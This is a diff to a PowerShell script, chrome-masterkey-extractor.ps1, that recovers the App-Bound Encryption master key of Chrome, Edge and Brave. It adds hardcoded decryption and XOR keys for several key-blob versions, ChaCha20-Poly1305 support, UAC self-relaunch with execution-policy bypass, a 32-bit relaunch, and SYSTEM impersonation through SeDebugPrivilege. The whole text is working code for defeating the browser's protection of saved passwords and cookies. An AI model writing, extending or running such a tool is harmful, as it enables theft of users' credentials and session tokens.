@@ -9,10 +9,14 @@
 #   .\chrome-masterkey-extractor.ps1
 #   .\chrome-masterkey-extractor.ps1 -Browser edge
 #   .\chrome-masterkey-extractor.ps1 -Browser brave
+#   .\chrome-masterkey-extractor.ps1 -Use32Bit
+#   .\chrome-masterkey-extractor.ps1 -NoElevate
 
 param(
     [ValidateSet("chrome","edge","brave","chromium","cft")]
-    [string]$Browser = "chrome"
+    [string]$Browser = "chrome",
+    [switch]$Use32Bit,
+    [switch]$NoElevate
 )
 
 # -- P/Invoke -----------------------------------------------------------------
@@ -88,12 +92,38 @@ Add-Type -AssemblyName System.Security
 # -- Constants ----------------------------------------------------------------
 $NCRYPT_SILENT = 0x40
 $SYSTEM_SID    = "S-1-5-18"
-$XOR_KEY = [byte[]]@(
+
+# Chrome App-Bound Encryption (v20) constants, selected by key-blob flag:
+#   flag 1  : Chrome 127-132  -> built-in AES-256-GCM key
+#   flag 2  : Chrome 133-136  -> built-in ChaCha20-Poly1305 key
+#   flag 3  : Chrome 137-156  -> CNG "Google Chromekey1" + XOR key
+#   flag 4  : Chrome 157+     -> CNG "Google Chromekey2" + XOR key
+#   flag 98 : Edge/derived    -> CNG "Google Chromekey1" + XOR key
+$FLAG1_AES_KEY = [byte[]]@(
+    0xB3,0x1C,0x6E,0x24,0x1A,0xC8,0x46,0x72,
+    0x8D,0xA9,0xC1,0xFA,0xC4,0x93,0x66,0x51,
+    0xCF,0xFB,0x94,0x4D,0x14,0x3A,0xB8,0x16,
+    0x27,0x6B,0xCC,0x6D,0xA0,0x28,0x47,0x87
+)
+$FLAG2_CHACHA_KEY = [byte[]]@(
+    0xE9,0x8F,0x37,0xD7,0xF4,0xE1,0xFA,0x43,
+    0x3D,0x19,0x30,0x4D,0xC2,0x25,0x80,0x42,
+    0x09,0x0E,0x2D,0x1D,0x7E,0xEA,0x76,0x70,
+    0xD4,0x1F,0x73,0x8D,0x08,0x72,0x96,0x60
+)
+$XOR_KEY_FLAG3 = [byte[]]@(
     0xCC,0xF8,0xA1,0xCE,0xC5,0x66,0x05,0xB8,
     0x51,0x75,0x52,0xBA,0x1A,0x2D,0x06,0x1C,
     0x03,0xA2,0x9E,0x90,0x27,0x4F,0xB2,0xFC,
     0xF5,0x9B,0xA4,0xB7,0x5C,0x39,0x23,0x90
 )
+$XOR_KEY_FLAG4 = [byte[]]@(
+    0x20,0x8A,0x6D,0xA7,0x11,0x4A,0x44,0xE6,
+    0xB4,0x63,0x11,0x4B,0xD9,0xDA,0x39,0x7E,
+    0x93,0x9A,0xDE,0xFE,0xDB,0xF4,0x58,0x81,
+    0x17,0x92,0x6B,0x0F,0x2C,0x50,0x31,0x58
+)
+$XOR_KEY = $XOR_KEY_FLAG3   # backwards-compatible alias
 
 $LocalStatePaths = @{
     chrome   = "$env:LOCALAPPDATA\Google\Chrome\User Data\Local State"
@@ -137,22 +167,23 @@ function Enable-Priv {
     return $true
 }
 
-# If SeDebugPrivilege is missing, relaunch elevated via UAC.
-$needsElevation = -not (Test-PrivInToken "SeDebugPrivilege")
-if ($needsElevation) {
-    Write-Host "[!] SeDebugPrivilege not present - relaunching via UAC..." -ForegroundColor Yellow
-    $argList = "-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`""
-    if ($Browser -ne "chrome") { $argList += " -Browser $Browser" }
-    try {
-        Start-Process -FilePath "powershell.exe" -Verb RunAs -ArgumentList $argList | Out-Null
-    } catch {
-        Write-Host "[-] Auto-elevation failed: $($_.Exception.Message)" -ForegroundColor Red
-        Write-Host "[-] Right-click PowerShell and select 'Run as administrator', then run the script again." -ForegroundColor Yellow
-        exit 1
+# Force 32-bit PowerShell (SysWOW64) when requested.
+if ($Use32Bit -and [IntPtr]::Size -eq 8) {
+    $exe32 = Join-Path $env:WINDIR "SysWOW64\WindowsPowerShell\v1.0\powershell.exe"
+    if (Test-Path $exe32) {
+        $argList = @("-NoProfile", "-ExecutionPolicy", "Bypass", "-File", $PSCommandPath, "-Use32Bit")
+        if ($Browser -ne "chrome") { $argList += @("-Browser", $Browser) }
+        Write-Host "[*] Relaunching with 32-bit PowerShell (SysWOW64)..." -ForegroundColor DarkGray
+        & $exe32 @argList
+        exit $LASTEXITCODE
+    } else {
+        Write-Host "[!] 32-bit PowerShell not found - continuing as 64-bit." -ForegroundColor Yellow
     }
-    Write-Host "[*] Elevated instance launched via UAC. You can close this window." -ForegroundColor DarkGray
-    exit 0
 }
+
+# NOTE: UAC elevation is only requested on the v20 path when an interactive
+# desktop is available. Non-interactive sessions (WinRM/SSH) continue without
+# elevation instead of silently spawning a hidden elevated process.
 
 function Get-TokenSid {
     param([IntPtr]$TokenHandle)
@@ -167,7 +198,7 @@ function Invoke-ImpersonateSystem {
 
     [void](Enable-Priv "SeDebugPrivilege")
     if (-not (Test-PrivInToken "SeDebugPrivilege")) {
-        Write-Host "[-] SeDebugPrivilege not available even elevated (policy restriction?)." -ForegroundColor Red
+        Write-Host "[-] SeDebugPrivilege not available - run as Administrator (v20 needs SYSTEM impersonation)." -ForegroundColor Red
         return $false
     }
 
@@ -236,12 +267,12 @@ function XorBytes {
 }
 
 function NCryptDecryptData {
-    param([byte[]]$Data)
+    param([byte[]]$Data, [string]$KeyName = "Google Chromekey1")
     $ph = [IntPtr]::Zero; $kh = [IntPtr]::Zero
     $st = [Ncp]::NCryptOpenStorageProvider([ref]$ph, "Microsoft Software Key Storage Provider", 0)
     if ($st -ne 0) { throw "NCryptOpenStorageProvider: 0x$($st.ToString('X8'))" }
-    $st = [Ncp]::NCryptOpenKey($ph, [ref]$kh, "Google Chromekey1", 0, 0)
-    if ($st -ne 0) { throw "NCryptOpenKey: 0x$($st.ToString('X8'))" }
+    $st = [Ncp]::NCryptOpenKey($ph, [ref]$kh, $KeyName, 0, 0)
+    if ($st -ne 0) { throw "NCryptOpenKey($KeyName): 0x$($st.ToString('X8'))" }
     $sz = 0
     [void][Ncp]::NCryptDecrypt($kh, $Data, $Data.Length, [IntPtr]::Zero, $null, 0, [ref]$sz, $NCRYPT_SILENT)
     $out = New-Object byte[] $sz
@@ -255,10 +286,13 @@ function NCryptDecryptData {
 function AesGcmDecrypt {
     param([byte[]]$Key, [byte[]]$IV, [byte[]]$CT, [byte[]]$Tag)
     $ah = [IntPtr]::Zero; $kh = [IntPtr]::Zero
-    [void][Bcp]::BCryptOpenAlgorithmProvider([ref]$ah, "AES", $null, 0)
+    $st = [Bcp]::BCryptOpenAlgorithmProvider([ref]$ah, "AES", $null, 0)
+    if ($st -ne 0) { throw "BCryptOpenAlgorithmProvider: 0x$($st.ToString('X8'))" }
     $cmVal = [Text.Encoding]::Unicode.GetBytes("ChainingModeGCM`0")
-    [void][Bcp]::BCryptSetProperty($ah, "ChainingMode", $cmVal, $cmVal.Length, 0)
-    [void][Bcp]::BCryptGenerateSymmetricKey($ah, [ref]$kh, [IntPtr]::Zero, 0, $Key, $Key.Length, 0)
+    $st = [Bcp]::BCryptSetProperty($ah, "ChainingMode", $cmVal, $cmVal.Length, 0)
+    if ($st -ne 0) { throw "BCryptSetProperty: 0x$($st.ToString('X8'))" }
+    $st = [Bcp]::BCryptGenerateSymmetricKey($ah, [ref]$kh, [IntPtr]::Zero, 0, $Key, $Key.Length, 0)
+    if ($st -ne 0) { throw "BCryptGenerateSymmetricKey: 0x$($st.ToString('X8'))" }
     $nPtr = [Runtime.InteropServices.Marshal]::AllocHGlobal($IV.Length)
     $tPtr = [Runtime.InteropServices.Marshal]::AllocHGlobal($Tag.Length)
     [Runtime.InteropServices.Marshal]::Copy($IV,  0, $nPtr, $IV.Length)
@@ -271,12 +305,42 @@ function AesGcmDecrypt {
     $aiPtr = [Runtime.InteropServices.Marshal]::AllocHGlobal([Runtime.InteropServices.Marshal]::SizeOf($ai))
     [Runtime.InteropServices.Marshal]::StructureToPtr($ai, $aiPtr, $false)
     $plain = New-Object byte[] $CT.Length; $sz = 0
-    [void][Bcp]::BCryptDecrypt($kh, $CT, $CT.Length, $aiPtr, $null, 0, $plain, $plain.Length, [ref]$sz, 0)
+    $st = [Bcp]::BCryptDecrypt($kh, $CT, $CT.Length, $aiPtr, $null, 0, $plain, $plain.Length, [ref]$sz, 0)
     [Runtime.InteropServices.Marshal]::FreeHGlobal($nPtr)
     [Runtime.InteropServices.Marshal]::FreeHGlobal($tPtr)
     [Runtime.InteropServices.Marshal]::FreeHGlobal($aiPtr)
     [void][Bcp]::BCryptDestroyKey($kh)
     [void][Bcp]::BCryptCloseAlgorithmProvider($ah, 0)
+    if ($st -ne 0) { throw "AES-GCM decrypt failed: 0x$($st.ToString('X8'))" }
+    return $plain[0..($sz-1)]
+}
+
+function ChaCha20Poly1305Decrypt {
+    param([byte[]]$Key, [byte[]]$IV, [byte[]]$CT, [byte[]]$Tag)
+    $ah = [IntPtr]::Zero; $kh = [IntPtr]::Zero
+    $st = [Bcp]::BCryptOpenAlgorithmProvider([ref]$ah, "CHACHA20_POLY1305", $null, 0)
+    if ($st -ne 0) { throw "BCryptOpenAlgorithmProvider: 0x$($st.ToString('X8'))" }
+    $st = [Bcp]::BCryptGenerateSymmetricKey($ah, [ref]$kh, [IntPtr]::Zero, 0, $Key, $Key.Length, 0)
+    if ($st -ne 0) { throw "BCryptGenerateSymmetricKey: 0x$($st.ToString('X8'))" }
+    $nPtr = [Runtime.InteropServices.Marshal]::AllocHGlobal($IV.Length)
+    $tPtr = [Runtime.InteropServices.Marshal]::AllocHGlobal($Tag.Length)
+    [Runtime.InteropServices.Marshal]::Copy($IV,  0, $nPtr, $IV.Length)
+    [Runtime.InteropServices.Marshal]::Copy($Tag, 0, $tPtr, $Tag.Length)
+    $ai = New-Object BCRYPT_AUTHENTICATED_CIPHER_MODE_INFO
+    $ai.cbSize        = [Runtime.InteropServices.Marshal]::SizeOf($ai)
+    $ai.dwInfoVersion = 1
+    $ai.pbNonce = $nPtr; $ai.cbNonce = $IV.Length
+    $ai.pbTag   = $tPtr; $ai.cbTag   = $Tag.Length
+    $aiPtr = [Runtime.InteropServices.Marshal]::AllocHGlobal([Runtime.InteropServices.Marshal]::SizeOf($ai))
+    [Runtime.InteropServices.Marshal]::StructureToPtr($ai, $aiPtr, $false)
+    $plain = New-Object byte[] $CT.Length; $sz = 0
+    $st = [Bcp]::BCryptDecrypt($kh, $CT, $CT.Length, $aiPtr, $null, 0, $plain, $plain.Length, [ref]$sz, 0)
+    [Runtime.InteropServices.Marshal]::FreeHGlobal($nPtr)
+    [Runtime.InteropServices.Marshal]::FreeHGlobal($tPtr)
+    [Runtime.InteropServices.Marshal]::FreeHGlobal($aiPtr)
+    [void][Bcp]::BCryptDestroyKey($kh)
+    [void][Bcp]::BCryptCloseAlgorithmProvider($ah, 0)
+    if ($st -ne 0) { throw "ChaCha20-Poly1305 decrypt failed: 0x$($st.ToString('X8'))" }
     return $plain[0..($sz-1)]
 }
 
@@ -291,7 +355,7 @@ function ParseKeyBlob {
         $r.Iv  = $Data[$off..($off+11)]; $off+=12
         $r.CT  = $Data[$off..($off+31)]; $off+=32
         $r.Tag = $Data[$off..($off+15)]
-    } elseif ($flag -in @(3,98)) {   # 98 = 0x62, seen on Edge
+    } elseif ($flag -in @(3,4,98)) {   # 98 = 0x62 (Edge); 4 = Chrome 157+ (Chromekey2)
         $r.EncAesKey = $Data[$off..($off+31)]; $off+=32
         $r.Iv        = $Data[$off..($off+11)]; $off+=12
         $r.CT        = $Data[$off..($off+31)]; $off+=32
@@ -326,6 +390,37 @@ $MasterKey = $null
 if ($isV20) {
     Write-Host "[*] Decryption path: DPAPI(SYSTEM) -> DPAPI(user) -> NCrypt -> XOR -> AES-GCM" -ForegroundColor DarkGray
 
+    # v20 needs SYSTEM impersonation -> SeDebugPrivilege -> Administrator.
+    if (-not (Test-PrivInToken "SeDebugPrivilege")) {
+        $sessionId = 0
+        try { $sessionId = (Get-Process -Id $PID).SessionId } catch {}
+        $interactive = [Environment]::UserInteractive -and ($sessionId -ne 0)
+
+        if (-not $NoElevate -and $interactive) {
+            Write-Host "[!] SeDebugPrivilege not present - relaunching via UAC..." -ForegroundColor Yellow
+            $argList = "-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`""
+            if ($Browser -ne "chrome") { $argList += " -Browser $Browser" }
+            if ($Use32Bit) { $argList += " -Use32Bit" }
+            try {
+                $proc = Start-Process -FilePath "powershell.exe" -Verb RunAs -ArgumentList $argList -PassThru
+                if ($proc) { $proc.WaitForExit() }
+            } catch {
+                Write-Host "[-] Auto-elevation failed: $($_.Exception.Message)" -ForegroundColor Red
+                Write-Host "[-] Right-click PowerShell and select 'Run as administrator', then run the script again." -ForegroundColor Yellow
+                exit 1
+            }
+            Write-Host "[*] Elevated instance finished. You can close this window." -ForegroundColor DarkGray
+            exit 0
+        }
+
+        if ($NoElevate) {
+            Write-Host "[!] Elevation suppressed (-NoElevate)." -ForegroundColor Yellow
+        } else {
+            Write-Host "[!] Non-interactive session - UAC prompt cannot be shown." -ForegroundColor Yellow
+        }
+        Write-Host "[!] Continuing without SeDebugPrivilege; v20 extraction will fail unless running as Administrator/SYSTEM." -ForegroundColor Yellow
+    }
+
     $appEnc  = [Convert]::FromBase64String($osCrypt.app_bound_encrypted_key)
     $hdr     = [Text.Encoding]::ASCII.GetString($appEnc[0..3])
     if ($hdr -ne "APPB") { Write-Host "[-] Invalid APPB header: $hdr" -ForegroundColor Red; exit 1 }
@@ -356,17 +451,37 @@ if ($isV20) {
     # Parse blob
     Write-Host "[*] Parsing key blob..." -ForegroundColor DarkGray
     $parsed = ParseKeyBlob -Data $second
-    Write-Host "[*] Flag: $($parsed.Flag)" -ForegroundColor DarkGray
+    $flag   = [int]$parsed.Flag
+    Write-Host "[*] Flag: $flag" -ForegroundColor DarkGray
 
-    # NCrypt as SYSTEM
-    Write-Host "[*] NCryptDecrypt (SYSTEM)..." -ForegroundColor DarkGray
-    if (-not (Invoke-ImpersonateSystem)) { exit 1 }
-    try {
-        $rawAes   = NCryptDecryptData -Data $parsed.EncAesKey
-        $finalKey = XorBytes -A $rawAes -B $XOR_KEY
-        $MasterKey = AesGcmDecrypt -Key $finalKey -IV $parsed.Iv -CT $parsed.CT -Tag $parsed.Tag
-    } finally {
-        [void][Adv32]::RevertToSelf()
+    if ($flag -eq 1) {
+        # Chrome 127-132: built-in AES-256-GCM key
+        $MasterKey = AesGcmDecrypt -Key $FLAG1_AES_KEY -IV $parsed.Iv -CT $parsed.CT -Tag $parsed.Tag
+    }
+    elseif ($flag -eq 2) {
+        # Chrome 133-136: built-in ChaCha20-Poly1305 key
+        $MasterKey = ChaCha20Poly1305Decrypt -Key $FLAG2_CHACHA_KEY -IV $parsed.Iv -CT $parsed.CT -Tag $parsed.Tag
+    }
+    else {
+        # flag 3  (Chrome 137-156) -> Google Chromekey1 + XOR_KEY_FLAG3
+        # flag 4  (Chrome 157+)     -> Google Chromekey2 + XOR_KEY_FLAG4
+        # flag 98 (Edge/derived)    -> Google Chromekey1 + XOR_KEY_FLAG3
+        switch ($flag) {
+            3       { $keyName = "Google Chromekey1"; $xorKey = $XOR_KEY_FLAG3 }
+            4       { $keyName = "Google Chromekey2"; $xorKey = $XOR_KEY_FLAG4 }
+            98      { $keyName = "Google Chromekey1"; $xorKey = $XOR_KEY_FLAG3 }
+            default { Write-Host "[-] Unsupported blob flag: $flag" -ForegroundColor Red; exit 1 }
+        }
+        # NCrypt as SYSTEM
+        Write-Host "[*] NCryptDecrypt (SYSTEM, $keyName)..." -ForegroundColor DarkGray
+        if (-not (Invoke-ImpersonateSystem)) { exit 1 }
+        try {
+            $rawAes   = NCryptDecryptData -Data $parsed.EncAesKey -KeyName $keyName
+            $finalKey = XorBytes -A $rawAes -B $xorKey
+            $MasterKey = AesGcmDecrypt -Key $finalKey -IV $parsed.Iv -CT $parsed.CT -Tag $parsed.Tag
+        } finally {
+            [void][Adv32]::RevertToSelf()
+        }
     }
 }
 
